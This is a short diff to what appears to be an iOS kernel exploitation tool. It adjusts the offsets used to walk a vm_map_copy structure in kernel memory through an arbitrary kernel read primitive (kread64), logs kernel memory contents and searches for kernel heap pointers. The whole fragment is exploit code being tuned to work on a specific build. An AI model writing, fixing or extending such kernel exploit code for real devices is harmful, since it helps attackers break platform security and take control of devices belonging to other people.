@@ -10247,15 +10247,14 @@ static void settings_run_actions_internal(BOOL pendingOnly, NSSet<NSString *> *r
                                             uint64_t v = kread64(backing + (uint64_t)i);
                                             log_user("[TERMINUS] VMCopy+%#02x = %#018llx\n", i, v);
                                         }
-                                        // The live vm_map_copy begins with the
-                                        // vm_map_header: +0x00 first entry,
-                                        // +0x08 last entry. The old
-                                        // off_vm_named_entry_size=0x20 is actually
-                                        // the named entry's size field, not a
-                                        // copy-entry pointer.
+                                        // vm_map_copy (12377): preamble 24B, then
+                                        // hdr: links.next@+0x18 (first entry),
+                                        // links.prev@+0x20 (last entry). The old
+                                        // off_vm_named_entry_size=0x20 read actually
+                                        // lands on links.prev, not a size field.
                                         uint64_t cands[2] = {
-                                            kread64(backing + 0x00),
-                                            kread64(backing + 0x08),
+                                            kread64(backing + 0x18),
+                                            kread64(backing + 0x20),
                                         };
                                         for (int j = 0; j < 2; j++) {
                                             if (!is_kheap_candidate(cands[j])) continue;
